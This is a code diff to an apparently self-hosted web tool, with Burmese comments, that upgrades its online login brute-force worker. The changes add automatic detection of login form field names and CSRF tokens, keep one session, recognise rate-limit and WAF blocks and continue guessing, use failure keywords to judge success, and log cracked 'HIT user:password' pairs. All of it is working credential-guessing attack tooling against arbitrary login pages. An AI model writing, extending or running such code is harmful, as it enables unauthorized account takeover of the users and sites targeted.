@@ -430,17 +430,78 @@ def _grab_csrf(sess, url, timeout=10):
     return None
 
 
+FAIL_WORDS = (
+    "incorrect", "invalid", "wrong", "failed", "failure", "denied",
+    "try again", "not match", "does not exist", "unknown user",
+    "မှား", "မမှန်", "မ ှန်",
+)
+
+
+def _has_pw_input(html):
+    """type=password ရှိလား — quote မပါတာကိုပါ ဖမ်းတယ် (bug fix)"""
+    return re.search(r'<input[^>]*type\s*=\s*["\']?password', html or "", re.I) is not None
+
+
+def _login_meta(sess, url, timeout):
+    """login form ရဲ့ field name တွေကို အလိုအလျောက် ရှာတယ်"""
+    try:
+        r = sess.get(url, timeout=timeout, allow_redirects=True)
+    except Exception:
+        return {}
+    html = r.text or ""
+    uf = pf = csrf = None
+    names = set()
+    for tag in re.findall(r"<input[^>]*>", html, re.I):
+        nm = re.search(r'name\s*=\s*["\']([^"\']+)', tag)
+        if not nm:
+            continue
+        name = nm.group(1)
+        names.add(name)
+        if re.search(r'type\s*=\s*["\']?password', tag, re.I):
+            pf = pf or name
+        elif re.search(r'type\s*=\s*["\']?(text|email|tel)', tag, re.I):
+            uf = uf or name
+    for pat in CSRF_PATTERNS:
+        mm = re.search(pat, html)
+        if mm:
+            csrf = mm.group(1)
+            break
+    return {"uf": uf, "pf": pf, "csrf": csrf, "names": names,
+            "status": r.status_code, "len": len(html)}
+
+
 def _brute_worker(runner, stats, stop, cfg):
     url = _target(cfg)
-    ufield = cfg.get("user_field", "username")
-    pfield = cfg.get("pass_field", "password")
+    ufield = (cfg.get("user_field") or "").strip()
+    pfield = (cfg.get("pass_field") or "").strip()
     success_marker = cfg.get("success_marker", "") or ""
     fail_marker = cfg.get("fail_marker", "") or ""
     auto_csrf = bool(cfg.get("auto_csrf", True))
+    auto_fields = bool(cfg.get("auto_fields", True))
     csrf_field = cfg.get("csrf_field", "_csrf") or "_csrf"
     delay = float(cfg.get("delay", 0))
     timeout = float(cfg.get("timeout", 12))
     extra = cfg.get("extra", {}) or {}
+
+    sess = _session(cfg)
+    token = None
+    if auto_fields or not ufield or not pfield:
+        meta = _login_meta(sess, url, timeout)
+        det_u, det_p = meta.get("uf"), meta.get("pf")
+        names = meta.get("names") or set()
+        if det_u and det_p:
+            new_u = ufield if (ufield and ufield in names) else det_u
+            new_p = pfield if (pfield and pfield in names) else det_p
+            if (new_u, new_p) != (ufield, pfield):
+                stats.event("fields auto: user=%s pass=%s (ထည့်ထားတာ: %s/%s)"
+                            % (new_u, new_p, ufield or "-", pfield or "-"))
+            ufield, pfield = new_u, new_p
+        elif not (ufield and pfield):
+            stats.event("field auto-detect မ အောင်ဘူး — ကိုယ်တိုင် ထည့်ပါ")
+        if meta.get("csrf") and not token:
+            token = meta["csrf"]
+    ufield = ufield or "username"
+    pfield = pfield or "password"
 
     q = cfg.get("_queue")
     while not stop.is_set():
@@ -449,8 +510,8 @@ def _brute_worker(runner, stats, stop, cfg):
         except Exception:
             return
 
-        sess = _session(cfg)
-        token = _grab_csrf(sess, url, timeout) if auto_csrf else None
+        if auto_csrf and not token:
+            token = _grab_csrf(sess, url, timeout)
         data = {ufield: user, pfield: pwd}
         data.update(extra)
         if token:
@@ -469,10 +530,11 @@ def _brute_worker(runner, stats, stop, cfg):
             continue
 
         lat = time.time() - t0
-        stats.hit(r.status_code, lat)
+        code = r.status_code
+        stats.hit(code, lat)
         body = r.text or ""
 
-        if r.status_code == 400 and "verify your data" in body.lower():
+        if code == 400 and "verify your data" in body.lower():
             # token went stale, refresh once
             token = _grab_csrf(sess, url, timeout)
             if token:
@@ -480,23 +542,32 @@ def _brute_worker(runner, stats, stop, cfg):
                 try:
                     r = sess.post(url, data=data, timeout=timeout, allow_redirects=True)
                     body = r.text or ""
-                    stats.hit(r.status_code, time.time() - t0)
+                    code = r.status_code
+                    stats.hit(code, time.time() - t0)
                 except Exception:
                     pass
 
+        # ---- ပိတ်ခံရလား (rate limit / WAF) ----
+        if code in (429, 503) or (code == 403 and not _has_pw_input(body)):
+            stats.attempt(user, pwd, False, note="blocked")
+            stats.event("BLOCKED  HTTP %s — rate limit/WAF" % code)
+            if delay == 0:
+                time.sleep(1.0)
+            continue
+
         success = False
-        note = ""
         if success_marker:
             success = success_marker in body
         elif fail_marker:
             success = fail_marker not in body
         else:
-            # heuristic: a login page still showing the password field = failed
-            success = ('type="password"' not in body) and r.status_code in (200, 302)
+            still_form = _has_pw_input(body)              # quote မပါတာကိုပါ ဖမ်း
+            err = any(w in body.lower()[:20000] for w in FAIL_WORDS)
+            success = (not still_form) and (not err) and code in (200, 302)
 
         if success:
             stats.attempt(user, pwd, True, note="HIT")
-            stats.event(f"HIT  {user}:{pwd}")
+            stats.event("HIT  %s:%s" % (user, pwd))
         else:
             stats.attempt(user, pwd, False)
 
@@ -805,9 +876,10 @@ PAGE = r"""<!DOCTYPE html>
         <input id="burl" placeholder="https://your-site.com/" spellcheck="false">
 
         <div class="row">
-          <div><label>User field</label><input id="ufield" value="username" spellcheck="false"></div>
-          <div><label>Pass field</label><input id="pfield" value="password" spellcheck="false"></div>
+          <div><label>User field</label><input id="ufield" placeholder="auto-detect" spellcheck="false"></div>
+          <div><label>Pass field</label><input id="pfield" placeholder="auto-detect" spellcheck="false"></div>
         </div>
+        <div class="hint">ဗလာ ထားရင် login page ကနေ field name ကို အလိုအလျောက် ရှာတယ် — yii2 ရဲ့ <code style="color:#2f463b">LoginForm[username]</code> စတာမျိုးပါ။</div>
 
         <div class="row">
           <div>
@@ -976,6 +1048,7 @@ $('runBrute').onclick = async () => {
     delay: +$('delay').value,
     success_marker: $('marker').value,
     auto_csrf: $('csrf').checked,
+    auto_fields: true,
     verify_tls: false
   };
   if(!cfg.url) return alert('Login URL ထည့်ပါ');
